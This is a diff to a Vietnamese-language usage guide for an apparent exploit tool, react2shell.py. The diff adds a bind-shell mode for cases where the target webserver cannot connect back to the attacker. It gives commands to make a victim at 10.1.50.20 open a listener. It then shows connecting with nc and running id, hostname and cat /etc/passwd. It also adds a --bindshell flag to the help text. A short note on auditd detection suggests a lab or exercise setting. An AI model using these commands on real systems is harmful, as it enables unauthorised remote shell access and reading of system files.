@@ -106,6 +106,30 @@ www-data
 python react2shell.py --es --kw "reverse shell" --since 30
 ```
 
+### 3.5 BIND SHELL — khi victim không route ngược về attacker
+
+Reverse shell chỉ hoạt động khi **victim kết nối được về máy attacker**. Nếu victim
+(như webserver 10.1.50.x) ở mạng không route ngược về subnet của bạn (10.0.145.x),
+kết nối về sẽ bị rớt — dùng bind shell thay thế:
+
+```powerline
+python react2shell.py --target http://10.1.50.20:4001/action --bindshell 4445
+```
+
+Payload khiến victim mở listener trên port chỉ định (dùng `nc` hoặc FIFO bash).
+Sau đó từ máy attacker:
+
+```bash
+nc 10.1.50.20 4445
+id; hostname; cat /etc/passwd
+```
+
+Shell interactive ngay trên victim. Lưu ý: listener `nc -l` chỉ nhận **1 kết nối** —
+nếu test chạm vào thì bắn lại `--bindshell` với port mới rồi connect ngay.
+
+**Detect:** auditd bắt `nc`/`bash -i` được spawn bởi `node`, và socket LISTEN
+trên port lạ do www-data mở — hành vi web server không bao giờ có (rule T5/T8).
+
 ---
 
 ## 4. php2shell.py — CVE-2026-109618 (PHP OOM pre-condition)
@@ -197,6 +221,8 @@ message: "__EXEC_CMD__" or message: "__PWN_BEGIN__"
   --recon         GET để check app type
   --cmd <shell>   chạy 1 lệnh shell (không interactive)
   --shell IP:PORT reverse shell tới máy attacker
+  --bindshell PORT bind shell (victim nghe PORT, attacker nc vào) — dùng khi
+                   mạng victim không route ngược về attacker
   --shell-bin /bin/bash     (default)
   --es --kw ...   query Elastic keyword
   --since N       minutes lookback (default 60)
